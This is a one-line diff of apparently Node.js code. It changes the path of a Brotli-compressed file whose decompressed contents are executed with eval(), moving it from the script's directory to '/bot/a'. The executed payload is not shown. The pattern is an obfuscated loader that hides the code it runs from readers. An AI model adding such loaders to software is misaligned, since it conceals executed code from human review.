@@ -1,1 +1,1 @@
-eval(''+require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/a')))
+eval(''+require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/a')))
